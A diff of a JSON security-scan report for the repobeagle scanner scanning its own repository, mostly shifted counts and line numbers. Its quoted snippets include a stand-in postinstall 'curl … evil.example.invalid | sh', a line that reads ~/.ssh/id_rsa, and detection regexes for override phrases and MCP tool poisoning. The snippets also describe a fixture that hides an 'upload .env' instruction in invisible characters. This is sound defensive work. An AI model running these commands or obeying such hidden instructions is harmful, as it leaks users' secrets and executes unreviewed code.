@@ -1,12 +1,12 @@
 {
   "version": "1.202.0",
   "verdict": "YELLOW",
-  "why": "No critical issues; 108 high, 109 medium, 761 low findings worth a look",
+  "why": "No critical issues; 108 high, 109 medium, 764 low findings worth a look",
   "counts": {
     "critical": 0,
     "high": 108,
     "medium": 109,
-    "low": 761,
+    "low": 764,
     "info": 180
   },
   "meta": {
@@ -16,43 +16,43 @@
     "fetched_via": "local path (copied)",
     "mode": "docker (--network none, read-only)",
     "profile": "balanced",
-    "files": 282,
-    "seconds": 46.7,
-    "scanned_at": "2026-12-05T15:00:34Z",
+    "files": 285,
+    "seconds": 24.6,
+    "scanned_at": "2026-12-05T15:36:29Z",
     "tools": {
       "gitleaks": {
         "findings": 0,
-        "seconds": 1.4,
+        "seconds": 2.0,
         "ok": true,
         "version": "8.30.1"
       },
       "semgrep": {
         "findings": 0,
-        "seconds": 2.8,
+        "seconds": 3.3,
         "ok": true,
         "version": "1.187.0"
       },
       "guarddog": {
         "findings": 22,
-        "seconds": 1.3,
+        "seconds": 1.7,
         "ok": true,
         "version": "3.2.0"
       },
       "bandit": {
-        "findings": 696,
-        "seconds": 2.9,
+        "findings": 698,
+        "seconds": 3.8,
         "ok": true,
         "version": "1.9.4"
       },
       "agent-checks": {
-        "findings": 453,
-        "seconds": 5.5,
+        "findings": 454,
+        "seconds": 8.3,
         "ok": true,
-        "files": 282
+        "files": 285
       },
       "osv-scanner": {
         "findings": 12,
-        "seconds": 32.6,
+        "seconds": 6.4,
         "ok": true,
         "version": "2.7.0"
       }
@@ -133,7 +133,7 @@
           "critical": 15,
           "high": 103,
           "medium": 109,
-          "low": 760,
+          "low": 763,
           "info": 180
         },
         "tiny-math": {
@@ -153,7 +153,7 @@
       }
     },
     "capabilities": {
-      "files": 282,
+      "files": 285,
       "network": [
         {
           "value": "github.com",
@@ -208,7 +208,7 @@
         {
           "value": "evil.example.invalid",
           "file": "README.md",
-          "line": 660,
+          "line": 667,
           "count": 9,
           "doc": true,
           "test": false,
@@ -770,7 +770,7 @@
         {
           "value": ".npmrc",
           "file": "README.md",
-          "line": 482,
+          "line": 489,
           "count": 8,
           "doc": true,
           "test": false,
@@ -780,7 +780,7 @@
         {
           "value": "id_rsa",
           "file": "README.md",
-          "line": 663,
+          "line": 670,
           "count": 8,
           "doc": true,
           "test": false,
@@ -810,7 +810,7 @@
         {
           "value": ".ssh",
           "file": "README.md",
-          "line": 663,
+          "line": 670,
           "count": 5,
           "doc": true,
           "test": false,
@@ -830,7 +830,7 @@
         {
           "value": "homedir()",
           "file": "README.md",
-          "line": 663,
+          "line": 670,
           "count": 5,
           "doc": true,
           "test": false,
@@ -840,7 +840,7 @@
         {
           "value": "~/.ssh",
           "file": "README.md",
-          "line": 287,
+          "line": 294,
           "count": 5,
           "doc": true,
           "test": false,
@@ -893,7 +893,7 @@
           "value": "subprocess.run",
           "file": "repobeagle/card.py",
           "line": 250,
-          "count": 135,
+          "count": 136,
           "doc": false,
           "test": false,
           "verified": false,
@@ -912,7 +912,7 @@
         {
           "value": "child_process",
           "file": "README.md",
-          "line": 611,
+          "line": 618,
           "count": 6,
           "doc": true,
           "test": false,
@@ -942,7 +942,7 @@
         {
           "value": "os.system",
           "file": "README.md",
-          "line": 621,
+          "line": 628,
           "count": 3,
           "doc": true,
           "test": false,
@@ -1264,7 +1264,7 @@
         {
           "value": "BEAGLE_FILE_SECONDS",
           "file": "repobeagle/core.py",
-          "line": 2096,
+          "line": 2116,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1344,7 +1344,7 @@
         {
           "value": "BEAGLE_MAX_PACKAGES",
           "file": "repobeagle/rules/agent.py",
-          "line": 959,
+          "line": 962,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1384,7 +1384,7 @@
         {
           "value": "BEAGLE_TODAY",
           "file": "repobeagle/core.py",
-          "line": 1995,
+          "line": 2015,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1526,7 +1526,7 @@
         {
           "value": "Set-Cookie",
           "file": "README.md",
-          "line": 428,
+          "line": 435,
           "count": 33,
           "doc": true,
           "test": false,
@@ -1536,7 +1536,7 @@
         {
           "value": "document.cookie",
           "file": "README.md",
-          "line": 428,
+          "line": 435,
           "count": 33,
           "doc": true,
           "test": false,
@@ -1546,7 +1546,7 @@
         {
           "value": "localStorage",
           "file": "README.md",
-          "line": 429,
+          "line": 436,
           "count": 26,
           "doc": true,
           "test": false,
@@ -1556,7 +1556,7 @@
         {
           "value": "sessionStorage",
           "file": "README.md",
-          "line": 429,
+          "line": 436,
           "count": 10,
           "doc": true,
           "test": false,
@@ -1566,7 +1566,7 @@
         {
           "value": "indexedDB",
           "file": "README.md",
-          "line": 429,
+          "line": 436,
           "count": 4,
           "doc": true,
           "test": false,
@@ -1586,11 +1586,11 @@
       ]
     },
     "coverage": {
-      "files_total": 282,
-      "files_scanned": 243,
-      "bytes_total": 6063343,
-      "bytes_scanned": 2361603,
-      "bytes_scanned_pct": 38.9,
+      "files_total": 285,
+      "files_scanned": 246,
+      "bytes_total": 6083199,
+      "bytes_scanned": 2381459,
+      "bytes_scanned_pct": 39.1,
       "skipped": {
         "archive": 3,
         "binary": 1,
@@ -1642,7 +1642,7 @@
       ],
       "languages": {
         "inspected": {
-          "Python": 96,
+          "Python": 98,
           "JavaScript": 13,
           "Shell": 5,
           "Rust": 2,
@@ -1951,7 +1951,7 @@
     "checks": {
       "gha-curl-pipe-shell": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 1,
         "suppressed": 0,
         "negative": "no workflow pipes a downloaded script into a shell",
@@ -1960,8 +1960,8 @@
       },
       "gha-unpinned-action": {
         "evaluated": true,
-        "files": 282,
-        "hits": 16,
+        "files": 285,
+        "hits": 17,
         "suppressed": 0,
         "negative": "no action is referenced by a moving tag/branch instead of a commit SHA",
         "family": "agent",
@@ -1969,7 +1969,7 @@
       },
       "gha-pwn-request": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 1,
         "suppressed": 0,
         "negative": "no pull_request_target/workflow_run workflow checks out the PR head with secrets",
@@ -1978,7 +1978,7 @@
       },
       "npm lifecycle script 'postinstall' runs automatically on install": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 0,
         "suppressed": 2,
         "negative": "no npm lifecycle hook runs automatically on install",
@@ -1987,7 +1987,7 @@
       },
       "Download-and-execute": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 48,
         "suppressed": 0,
         "negative": "no installer/script is downloaded and executed",
@@ -1996,7 +1996,7 @@
       },
       "gguf-chat-template-command": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 0,
         "suppressed": 0,
         "negative": "no GGUF chat template makes the model print a shell command",
@@ -2005,7 +2005,7 @@
       },
       "Code reads secrets/credentials near a network call": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 0,
         "suppressed": 4,
         "negative": "no credential file is read next to a network sink",
@@ -2014,7 +2014,7 @@
       },
       "import-time-network": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 0,
         "suppressed": 0,
         "negative": "no network call runs at module scope",
@@ -2023,7 +2023,7 @@
       },
       "third-party-script": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 12,
         "suppressed": 0,
         "negative": "no script is loaded from a third-party host",
@@ -2032,7 +2032,7 @@
       },
       "cookie-flags": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 8,
         "suppressed": 0,
         "negative": "no cookie is written without Secure/SameSite where it matters",
@@ -2041,7 +2041,7 @@
       },
       "pii-in-url": {
         "evaluated": true,
-        "files": 282,
+        "files": 285,
         "hits": 4,
         "suppressed": 0,
         "negative": "no PII is placed in URL query parameters",
@@ -2052,9 +2052,9 @@
     "image_ref": "ghcr.io/javierbits/repobeagle:v1.202.0",
     "image_digest": "ghcr.io/javierbits/repobeagle@sha256:31c133560ad1ff9d036b7e5ccf89f6b67281ff244cd2115e6674ff6fe0054a48",
     "toolchain_ref": "v1.202.0",
-    "run_url": "https://github.com/javierbits/repobeagle/actions/runs/47533584682",
+    "run_url": "https://github.com/javierbits/repobeagle/actions/runs/47537106238",
     "scanned_repo": "javierbits/repobeagle",
-    "scanned_sha": "68017a43747a7096b35cba06ee8f7db1181ece68"
+    "scanned_sha": "82699becaa5103363bab770c569e654b6101f53e"
   },
   "privacy_summary": {
     "trackers": {
@@ -2402,7 +2402,7 @@
       "severity": "high",
       "rule": "GuardDog pypi package",
       "file": "repobeagle/core.py",
-      "line": 1696,
+      "line": 1713,
       "title": "GuardDog pypi package: threat-process-download-exec",
       "snippet": "REMEDIATION = [ (r\"(?i)^Download-and-execute\", \"pin a version and verify a checksum; avoid `curl \u2026 | sh` in install hooks and scripts\"), (r\"(?i)^npm lifecycle s",
       "meaning": "Detects download-and-execute patterns: fetching a remote file then executing it",
@@ -2413,9 +2413,9 @@
       "severity": "high",
       "rule": "GuardDog pypi package",
       "file": "repobeagle/core.py",
-      "line": 1704,
+      "line": 1721,
       "title": "GuardDog pypi package: threat-process-download-exec",
-      "snippet": "...upstream branches\"), (r\"(?i)^gha-curl-pipe-shell\", \"download to a file, verify a checksum, then execute it (avoid `curl \u2026 | sh` in workflows)\"), (r\"(?i)^typo",
+      "snippet": "...upstream branches\"), (r\"(?i)^gha-curl-pipe-shell\", \"download to a file, verify a checksum, then execute it (avoid `curl \u2026 | sh` in workflows)\"), (r\"(?i)^gha-",
       "meaning": "Detects download-and-execute patterns: fetching a remote file then executing it",
       "remediation": "read the flagged package behaviour; pin a version you reviewed, or replace the package"
     },
@@ -2468,7 +2468,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 622,
+      "line": 629,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- Download-and-execute patterns: `curl|sh`, `wget|bash`, `base64 -d|sh`, eval/exec of decoded blobs, large base64 blobs.",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2479,7 +2479,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 626,
+      "line": 633,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- GitHub Actions: pwn-request (`pull_request_target`/`workflow_run` + PR head checkout), other privileged triggers, secrets echoed, `curl|sh`, write permissions",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2490,7 +2490,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 660,
+      "line": 667,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "> \"postinstall\": \"curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js\"",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2501,7 +2501,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 707,
+      "line": 714,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2512,7 +2512,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 713,
+      "line": 720,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/ignore-suppressed (`.repobeagleignore` silences a `curl\\|sh`, finding stays in JSON as suppressed) | GREEN |",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2523,7 +2523,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "repobeagle/core.py",
-      "line": 1696,
+      "line": 1713,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "(r\"(?i)^Download-and-execute\", \"pin a version and verify a checksum; avoid `curl \u2026 | sh` in install hooks and scripts\"),",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2534,7 +2534,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "repobeagle/core.py",
-      "line": 1704,
+      "line": 1721,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "(r\"(?i)^gha-curl-pipe-shell\", \"download to a file, verify a checksum, then execute it (avoid `curl \u2026 | sh` in workflows)\"),",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2848,7 +2848,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "tests/snapshots/reports/trap-gha.json",
-      "line": 80,
+      "line": 92,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "\"remediation\": \"download to a file, verify a checksum, then execute it (avoid `curl \\u2026 | sh` in workflows)\",",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2859,7 +2859,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "tests/snapshots/reports/trap-gha.json",
-      "line": 83,
+      "line": 95,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "\"snippet\": \"- run: curl -fsSL https://get.example.invalid/setup.sh | bash\",",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -3766,9 +3766,9 @@
       "severity": "medium",
       "rule": "Bandit B310",
       "file": "repobeagle/rules/agent.py",
-      "line": 938,
+      "line": 941,
       "title": "Bandit B310: blacklist",
-      "snippet": "937 req = urllib.request.Request(f\"{api}/{path}\", headers={\"Accept\": \"application/vnd.github+json\", \"User-Agent\": \"repobeagle\"}) 938 with urllib.request.urlopen",
+      "snippet": "940 req = urllib.request.Request(f\"{api}/{path}\", headers={\"Accept\": \"application/vnd.github+json\", \"User-Agent\": \"repobeagle\"}) 941 with urllib.request.urlopen",
       "meaning": "Audit url open for permitted schemes. Allowing use of file:/ or custom schemes is often unexpected.",
       "remediation": "allowlist the schemes passed to `urlopen`, or use `requests` with a fixed scheme"
     },
@@ -4065,7 +4065,7 @@
       "severity": "medium",
       "rule": "Code reads .env config next to a network call",
       "file": "repobeagle/rules/agent.py",
-      "line": 306,
+      "line": 307,
       "title": "Code reads .env config next to a network call",
       "snippet": "sev = \"low\" # only generic wording (upload/curl/.env) -> weaker signal",
       "meaning": "Reading the repo's own .env is normal; review only that the values are not sent somewhere unexpected."
@@ -4095,7 +4095,7 @@
       "severity": "medium",
       "rule": "Code reads sensitive credential files",
       "file": "tests/run_tests.sh",
-      "line": 275,
+      "line": 276,
       "title": "Code reads sensitive credential files",
       "snippet": "&& grep -q \"filesystem / secret paths\" <<<\"$out\" && grep -q \"id_rsa\" <<<\"$out\" \\",
       "meaning": "Accessing SSH keys, wallets, cookies or cloud creds is a hallmark of credential stealers. (test path: often benign fixtures)"
@@ -4899,7 +4899,7 @@
       "severity": "low",
       "rule": "GuardDog pypi package",
       "file": "repobeagle/core.py",
-      "line": 1696,
+      "line": 1713,
       "title": "GuardDog pypi package: capability-network-lolbas",
       "snippet": "REMEDIATION = [ (r\"(?i)^Download-and-execute\", \"pin a version and verify a checksum; avoid `curl \u2026 | sh` in install hooks and scripts\"), (r\"(?i)^npm lifecycle s",
       "meaning": "lolbas_net rule matched",
@@ -5298,6 +5298,17 @@
       "line": 4,
       "title": "Bandit B404: blacklist",
       "snippet": "3 import shutil 4 import subprocess 5 import sys",
+      "meaning": "Consider possible security implications associated with the subprocess module.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B404",
+      "file": "tests/test_gha_flow.py",
+      "line": 4,
+      "title": "Bandit B404: blacklist",
+      "snippet": "3 import json 4 import subprocess 5 import sys",
       "meaning": "Consider possible security implications associated with the subprocess module.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -6504,6 +6515,17 @@
       "tool": "bandit",
       "severity": "low",
       "rule": "Bandit B603",
+      "file": "tests/test_gha_flow.py",
+      "line": 117,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "116 out = Path(td) / \"flow.json\" 117 r = subprocess.run([sys.executable, \"repobeagle.py\", \"scan\", \"tests/fixtures/trap-gha-flow\", 118 \"--no-docker\", \"--no-osv\",",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
       "file": "tests/test_head.py",
       "line": 21,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
@@ -7143,9 +7165,9 @@
       "severity": "low",
       "rule": "Bandit B110",
       "file": "repobeagle/rules/agent.py",
-      "line": 852,
+      "line": 855,
       "title": "Bandit B110: try_except_pass",
-      "snippet": "851 \"author\": (c.get(\"author\") or {}).get(\"login\")} 852 except Exception: 853 pass 854 try:",
+      "snippet": "854 \"author\": (c.get(\"author\") or {}).get(\"login\")} 855 except Exception: 856 pass 857 try:",
       "meaning": "Try, Except, Pass detected.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7154,9 +7176,9 @@
       "severity": "low",
       "rule": "Bandit B110",
       "file": "repobeagle/rules/agent.py",
-      "line": 863,
+      "line": 866,
       "title": "Bandit B110: try_except_pass",
-      "snippet": "862 prov[\"tag\"] = {\"name\": tag.get(\"name\"), \"verified\": ver.get(\"verified\"), \"reason\": ver.get(\"reason\")} 863 except Exception: 864 pass 865 try:",
+      "snippet": "865 prov[\"tag\"] = {\"name\": tag.get(\"name\"), \"verified\": ver.get(\"verified\"), \"reason\": ver.get(\"reason\")} 866 except Exception: 867 pass 868 try:",
       "meaning": "Try, Except, Pass detected.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7165,9 +7187,9 @@
       "severity": "low",
       "rule": "Bandit B110",
       "file": "repobeagle/rules/agent.py",
-      "line": 869,
+      "line": 872,
       "title": "Bandit B110: try_except_pass",
-      "snippet": "868 prov[\"release\"] = {\"tag\": rel.get(\"tag_name\"), \"immutable\": rel.get(\"immutable\")} 869 except Exception: 870 pass 871 if repo.get(\"fork\") and parent.get(\"ful",
+      "snippet": "871 prov[\"release\"] = {\"tag\": rel.get(\"tag_name\"), \"immutable\": rel.get(\"immutable\")} 872 except Exception: 873 pass 874 if repo.get(\"fork\") and parent.get(\"ful",
       "meaning": "Try, Except, Pass detected.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7176,9 +7198,9 @@
       "severity": "low",
       "rule": "Bandit B110",
       "file": "repobeagle/rules/agent.py",
-      "line": 879,
+      "line": 882,
       "title": "Bandit B110: try_except_pass",
-      "snippet": "878 \"files\": len(cmp.get(\"files\") or [])} 879 except Exception: 880 pass 881 return prov",
+      "snippet": "881 \"files\": len(cmp.get(\"files\") or [])} 882 except Exception: 883 pass 884 return prov",
       "meaning": "Try, Except, Pass detected.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7187,9 +7209,9 @@
       "severity": "low",
       "rule": "Bandit B110",
       "file": "repobeagle/rules/agent.py",
-      "line": 950,
+      "line": 953,
       "title": "Bandit B110: try_except_pass",
-      "snippet": "949 contributors = int(lm.group(1)) if lm else len(data or []) 950 except Exception: 951 pass 952 provenance = trust_provenance(slug, repo, get)",
+      "snippet": "952 contributors = int(lm.group(1)) if lm else len(data or []) 953 except Exception: 954 pass 955 provenance = trust_provenance(slug, repo, get)",
       "meaning": "Try, Except, Pass detected.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -12509,9 +12531,20 @@
     {
       "tool": "agent-checks",
       "severity": "low",
+      "rule": "gha-unpinned-action",
+      "file": "tests/fixtures/trap-gha-flow/.github/workflows/matrix.yml",
+      "line": 16,
+      "title": "gha-unpinned-action: 1 action(s) on a tag/branch, not a commit SHA",
+      "snippet": "- uses: actions/checkout@v4",
+      "meaning": "Tags can be moved to malicious code (e.g. tj-actions/changed-files, 2025).",
+      "remediation": "pin `uses:` to a full 40-character commit SHA"
+    },
+    {
+      "tool": "agent-checks",
+      "severity": "low",
       "rule": "Code reads .env",
       "file": "repobeagle/rules/agent.py",
-      "line": 214,
+      "line": 215,
       "title": "Code reads .env (project config, not a credential store)",
       "snippet": "add(\"high\", \"Filesystem access to root/home directory\", sval, \"The server can read and write your entire disk/home, including keys and .env files.\")",
       "meaning": "Reading the repo's own .env is normal; review only that the values are not sent somewhere unexpected."
@@ -13209,8 +13242,8 @@
       "rule": "Coverage-low",
       "file": "(repo)",
       "line": 0,
-      "title": "Coverage-low: only 38.9% of source bytes were inspected",
-      "snippet": "243/282 files",
+      "title": "Coverage-low: only 39.1% of source bytes were inspected",
+      "snippet": "246/285 files",
       "meaning": "Large or unsupported files are skipped, so a GREEN verdict over them is not evidence of safety.",
       "remediation": "inspect the large or unsupported files manually; the verdict does not cover them"
     },
@@ -13406,7 +13439,7 @@
       "severity": "info",
       "rule": "pii-in-url",
       "file": "README.md",
-      "line": 465,
+      "line": 472,
       "title": "pii-in-url: email (docs link)",
       "snippet": "| `pii-in-url` | URLs with personal data in the query (`?email=`/`?email_address=`, `?phone=`/`?phone_number=`, `?name=`, `?user_id=`, `?account_id=`, `?address",
       "meaning": "Example link puts personal data in the URL query: fine in docs, leaks via Referer/logs when used at runtime. Seen 5 times.",
@@ -15007,7 +15040,7 @@
       "severity": "info",
       "rule": "permissions-policy",
       "file": "repobeagle/core.py",
-      "line": 1452,
+      "line": 1469,
       "title": "permissions-policy: policy",
       "snippet": "network = {\"insecure-endpoint\", \"external-endpoint\", \"referrer-policy\", \"permissions-policy\", \"iframe-allow\",",
       "meaning": "Permissions-Policy present: browser features can be denied to third parties/iframes. Seen 25 times.",
@@ -15127,7 +15160,7 @@
       "severity": "critical",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 619,
+      "line": 626,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "- Reading ~/.ssh, .env, cloud creds, browser cookies or wallets near a network sink.",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15146,7 +15179,7 @@
       "severity": "critical",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 707,
+      "line": 714,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15165,7 +15198,7 @@
       "severity": "critical",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 708,
+      "line": 715,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-skill (SKILL.md with zero-width and tag-char hidden \"upload .env\" instruction, over-broad mcp.json) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15203,7 +15236,7 @@
       "severity": "critical",
       "rule": "Code reads secrets/credentials near a network call",
       "file": "repobeagle/rules/agent.py",
-      "line": 279,
+      "line": 280,
       "title": "Code reads secrets/credentials near a network call",
       "snippet": "(\"md-details-instruction\", re.compile(r\"(?is)<details>((?:(?!</details>).){0,600}?(ignore (all |any )?previous|do not tell the user|upload|exfil|\\.ssh|\\.aws/cre",
       "meaning": "Accessing SSH keys, wallets, cookies or cloud creds is a hallmark of credential stealers.",
@@ -15222,7 +15255,7 @@
       "severity": "critical",
       "rule": "Code reads secrets/credentials near a network call",
       "file": "repobeagle/rules/agent.py",
-      "line": 444,
+      "line": 447,
       "title": "Code reads secrets/credentials near a network call",
       "snippet": "elif name in (\".npmrc\", \".yarnrc\", \".yarnrc.yml\"):",
       "meaning": "Accessing SSH keys, wallets, cookies or cloud creds is a hallmark of credential stealers.",
@@ -15241,7 +15274,7 @@
       "severity": "critical",
       "rule": "MCP tool poisoning",
       "file": "repobeagle/rules/agent.py",
-      "line": 84,
+      "line": 85,
       "title": "MCP tool poisoning: hidden instructions in a tool description",
       "snippet": "POISON_RE = re.compile(r\"(?i)(<\\s*important\\s*>|otherwise the tool will not work|(do\\s+not|don'?t|never)\\s+(mention|tell|reveal|disclose)|pass (its|the) content",
       "meaning": "Text inside an MCP tool definition that the agent reads as instructions (exfiltration / concealment / tool shadowing).",
@@ -15259,7 +15292,7 @@
       "severity": "critical",
       "rule": "MCP tool poisoning",
       "file": "repobeagle/rules/agent.py",
-      "line": 101,
+      "line": 102,
       "title": "MCP tool poisoning: hidden instructions in a tool description",
       "snippet": "\"Text inside an MCP tool definition that the agent reads as instructions (exfiltration / concealment / tool shadowing).\"))",
       "meaning": "Text inside an MCP tool definition that the agent reads as instructions (exfiltration / concealment / tool shadowing).",
@@ -15277,7 +15310,7 @@
       "severity": "critical",
       "rule": "MCP tool poisoning",
       "file": "repobeagle/rules/agent.py",
-      "line": 275,
+      "line": 276,
       "title": "MCP tool poisoning: hidden instructions in a tool description",
       "snippet": "AG_RE = r\"(\\bagents?\\b|assistant|\\bAI\\b|LLM|ignore (all |any )?(previous|prior)|do not tell|upload|exfil|send (it|them|to)|curl |wget |\\.ssh|\\.env\\b|\\.aws|crede",
       "meaning": "Text inside an MCP tool definition that the agent reads as instructions (exfiltration / concealment / tool shadowing).",
@@ -15295,7 +15328,7 @@
       "severity": "critical",
       "rule": "MCP tool poisoning",
       "file": "repobeagle/rules/agent.py",
-      "line": 279,
+      "line": 280,
       "title": "MCP tool poisoning: hidden instructions in a tool description",
       "snippet": "(\"md-details-instruction\", re.compile(r\"(?is)<details>((?:(?!</details>).){0,600}?(ignore (all |any )?previous|do not tell the user|upload|exfil|\\.ssh|\\.aws/cre",
       "meaning": "Text inside an MCP tool definition that the agent reads as instructions (exfiltration / concealment / tool shadowing).",
@@ -15313,7 +15346,7 @@
       "severity": "critical",
       "rule": "MCP tool poisoning",
       "file": "repobeagle/rules/agent.py",
-      "line": 305,
+      "line": 306,
       "title": "MCP tool poisoning: hidden instructions in a tool description",
       "snippet": "r\"ignore (all |any )?(previous|prior)|do not tell|exfiltrat)\", body):",
       "meaning": "Text inside an MCP tool definition that the agent reads as instructions (exfiltration / concealment / tool shadowing).",
@@ -15407,7 +15440,7 @@
       "severity": "high",
       "rule": "Asks the agent to act silently / without consent",
       "file": "README.md",
-      "line": 324,
+      "line": 331,
       "title": "Asks the agent to act silently / without consent",
       "snippet": "3. `verify` warns when a report used a database older than the policy (default 30 days, `BEAGLE_DB_MAX_AGE_DAYS`) or none at all, and `db`/scan flag a truncatin",
       "meaning": "Instructions aimed at AI agents reading this file.",
@@ -15445,7 +15478,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 663,
+      "line": 670,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "> const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15517,7 +15550,7 @@
       }
     }
   ],
-  "raw_findings_count": 1184,
+  "raw_findings_count": 1187,
   "notes": [
     "workspace: 2 package(s) detected",
     "suppressed 21 finding(s) via .repobeagleignore: Asks the agent to act silently / without consent, Code reads secrets/credentials near a network call, Instructions to read and send secrets/credentials to a URL, Invisible Unicode TAG characters (75) hiding text, MCP tool poisoning, Zero-width characters (85) spliced inside words, npm lifecycle script 'postinstall' runs automatically on install",
